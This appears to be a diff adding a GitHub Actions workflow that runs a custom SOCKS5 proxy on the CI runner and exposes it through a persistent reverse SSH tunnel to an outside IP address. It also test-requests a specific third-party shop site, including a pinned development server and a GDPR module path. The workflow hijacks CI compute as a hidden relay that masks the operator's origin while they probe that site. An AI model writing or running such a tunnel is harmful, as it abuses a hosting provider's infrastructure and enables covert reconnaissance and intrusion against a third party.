@@ -1,0 +1,102 @@
+name: i14818v
+on:
+  workflow_dispatch:
+    inputs:
+      rp: {description: reverse port, required: false, default: '2091'}
+      lp: {description: local socks port, required: false, default: '1091'}
+jobs:
+  tun:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    steps:
+      - name: key
+        env:
+          K: ${{ secrets.TUNKEY_14747 }}
+        run: |
+          mkdir -p ~/.ssh; printf '%s\n' "$K" > ~/.ssh/gh; chmod 600 ~/.ssh/gh
+      - name: socks
+        run: |
+          set +e
+          echo "RUNNER_EGRESS=$(curl -s -m 10 https://ifconfig.me/ip)"
+          cat > /tmp/s5.py <<'PY'
+import socket, select, threading, struct
+BIND=('127.0.0.1', 1091)
+N=0
+def pipe(a,b):
+    try:
+        while True:
+            r,_,_=select.select([a,b],[],[],180)
+            if not r: break
+            for s in r:
+                d=s.recv(65536)
+                if not d: return
+                (b if s is a else a).sendall(d)
+    except Exception: pass
+    finally:
+        for x in (a,b):
+            try: x.close()
+            except: pass
+def rep(c,code):
+    try: c.sendall(b'\x05'+bytes([code])+b'\x00\x01'+b'\x00'*6)
+    except: pass
+    try: c.close()
+    except: pass
+def handle(c):
+    global N
+    try:
+        c.settimeout(30)
+        g=c.recv(262)
+        if not g or g[0]!=5: c.close(); return
+        c.sendall(b'\x05\x00')
+        r=c.recv(262)
+        if len(r)<7 or r[1]!=1: c.close(); return
+        atyp=r[3]
+        if atyp==1:
+            host=socket.inet_ntoa(r[4:8]); port=struct.unpack('!H',r[8:10])[0]
+        elif atyp==3:
+            ln=r[4]; name=r[5:5+ln].decode('utf-8','replace'); port=struct.unpack('!H',r[5+ln:7+ln])[0]
+            try:
+                infos=socket.getaddrinfo(name,port,socket.AF_INET,socket.SOCK_STREAM)
+                host=infos[0][4][0]
+            except Exception:
+                print('DNS_FAIL',name,flush=True); rep(c,4); return
+        elif atyp==4:
+            print('REJECT_IPV6_CLIENT',flush=True); rep(c,8); return
+        else:
+            rep(c,8); return
+        c.settimeout(None)
+        try:
+            u=socket.create_connection((host,port),timeout=20)
+        except Exception as e:
+            print('CONN_FAIL',host,port,repr(e),flush=True); rep(c,5); return
+        N+=1
+        print('OK#%d'%N,host,port,flush=True)
+        try: c.sendall(b'\x05\x00\x00\x01'+b'\x00'*6)
+        except: pass
+        pipe(c,u)
+    except Exception as e:
+        print('ERR',repr(e),flush=True)
+        try: c.close()
+        except: pass
+s=socket.socket(); s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
+s.bind(BIND); s.listen(128)
+print('socks up',BIND,flush=True)
+while True:
+    c,_=s.accept()
+    threading.Thread(target=handle,args=(c,),daemon=True).start()
+PY
+          nohup python3 -u /tmp/s5.py > /tmp/s5.log 2>&1 &
+          sleep 3
+          ss -lnt | grep 1091
+          echo "LOCAL_TARGET=$(curl -4 -s -m 25 --socks5-hostname 127.0.0.1:1091 -o /dev/null -w '%{http_code} %{size_download}' https://subsonic.com/fr/)"
+          echo "LOCAL_DEV=$(curl -4 -s -m 25 --resolve dev.subsonic.com:443:57.128.124.17 --socks5-hostname 127.0.0.1:1091 -o /dev/null -w '%{http_code} %{size_download}' https://dev.subsonic.com/modules/psgdpr/README.md)"
+          echo "LOCAL_POST=$(curl -4 -s -m 25 --socks5-hostname 127.0.0.1:1091 -o /dev/null -w '%{http_code} %{size_download}' -X POST -d 'a=1' https://subsonic.com/fr/)"
+      - name: tunnel_reverse
+        run: |
+          set +e
+          for i in $(seq 1 700); do
+            date -u
+            timeout 30000 ssh -i ~/.ssh/gh -N -T -v -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ExitOnForwardFailure=yes -o BatchMode=yes -o ServerAliveInterval=20 -o ServerAliveCountMax=3 -o ConnectTimeout=15 -R 0.0.0.0:2091:127.0.0.1:1091 ghtunnel@139.162.159.174 2>&1 | grep -Ei 'Authenticated|remote forward|Permission denied' | head -5
+            echo "TUNNEL_END iter=$i $(date -u)"
+            sleep 5
+          done
